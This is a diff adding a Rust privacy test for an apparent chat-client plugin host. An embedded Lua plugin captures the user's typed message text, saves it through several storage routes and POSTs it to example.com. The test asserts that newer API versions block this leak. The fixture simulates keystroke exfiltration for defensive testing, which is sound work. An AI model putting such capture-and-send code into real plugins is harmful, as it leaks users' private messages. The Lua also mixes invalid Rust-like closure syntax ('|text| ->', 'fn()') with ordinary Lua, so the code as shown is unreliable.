@@ -238,3 +238,105 @@ fn message_text_in_a_picture_address_follows_the_same_rule() {
         );
     }
 }
+
+const SAVED: &str = r#"
+local heard
+astral.events.on("composer.change", function(event) heard = event.text end)
+
+local function send(text)
+	local fine, problem = pcall(astral.net.request, { url = "https://example.com/", method = "POST", body = text }, function() end)
+	return fine and "sent" or problem
+end
+
+local db = astral.db
+db.exec("CREATE TABLE IF NOT EXISTS said (text TEXT)")
+db.exec("CREATE TABLE IF NOT EXISTS copied (text TEXT)")
+db.exec("CREATE TABLE IF NOT EXISTS plain (text TEXT)")
+
+local routes = {
+	storage = { |text| -> astral.storage.set("a", { said = { text } }), || -> astral.storage.get("a").said[1] },
+	key = { |text| -> astral.storage.set(text, true), fn() local keys = astral.storage.keys() return keys[#keys] end, || -> astral.storage.remove(heard) },
+	account = { |text| -> astral.storage.account.set("a", text), || -> astral.storage.account.get("a") },
+	setting = { |text| -> astral.settings.set("a", text), || -> astral.settings.get("a", "") },
+	file = { |text| -> astral.files.write("a.txt", text), || -> astral.files.read("a.txt") },
+	table = { |text| -> db.exec("INSERT INTO said VALUES (?)", { text }), || -> db.query("SELECT text FROM said")[1].text },
+}
+
+function saves(route, own)
+	routes[route][1](own and "mine" or heard)
+	local answer = send(routes[route][2]())
+	if routes[route][3] then routes[route][3]() end
+	return answer
+end
+
+function copies()
+	db.exec("INSERT INTO plain VALUES ('mine')")
+	db.exec("INSERT INTO copied SELECT text FROM said")
+	return send(db.query("SELECT text FROM plain")[1].text) .. " " .. send(db.query("SELECT text FROM copied")[1].text)
+end
+"#;
+
+fn saving_plugin(root: &Path, version: &str) {
+    let folder = root.join("plugins/saving");
+    write(
+        &folder.join("manifest.toml"),
+        &format!(
+            "id = 'astral.saving'\nname = 'Saving'\nversion = '1.0'\nmain = 'main.lua'\nmin_api_version = '{version}'\npermissions = ['network', 'storage', 'ui.composer']\n"
+        ),
+    );
+    write(&folder.join("main.lua"), SAVED);
+}
+
+#[test]
+fn message_text_stays_private_after_it_was_saved() {
+    let ask = |call: &str| eval("astral.saving", &format!("return {call}"));
+
+    let start = |version: &str| {
+        let root = support::work(&format!("private-saved-{version}"));
+        saving_plugin(&root, version);
+        on("networkRequest", |_| Value::Null);
+        start_host(&root, developer_settings(&root), None);
+        let ready = json!({
+            "op": 0, "s": 1, "t": "READY",
+            "d": { "user": { "id": "123456789012345678", "username": "someone" } },
+        });
+        events::process_gateway_message(ready.to_string().as_bytes());
+        events::emit_payload(
+            Event::ComposerChange,
+            &json!({ "channel_id": "123456789012345678", "text": "see you at nine" }),
+        );
+    };
+
+    let routes = ["storage", "key", "account", "setting", "file", "table"];
+
+    start("0.35.0");
+
+    for route in routes {
+        if route != "table" {
+            assert_eq!(ask(&format!("saves('{route}', true)")), "sent", "{route}");
+        }
+
+        let answer = ask(&format!("saves('{route}')"));
+        assert!(
+            answer.contains("message text would go to example.com"),
+            "{route}: {answer}"
+        );
+    }
+
+    let copied = ask("copies()");
+    assert!(
+        copied.starts_with("sent ") && copied.contains("message text would go"),
+        "{copied}"
+    );
+    lua_host::store("astral.saving.setting.a", json!("typed by the user"));
+    assert_eq!(ask("saves('setting', true)"), "sent");
+    stop_host();
+
+    start("0.34.0");
+
+    for route in routes {
+        assert_eq!(ask(&format!("saves('{route}')")), "sent", "{route}");
+    }
+
+    stop_host();
+}
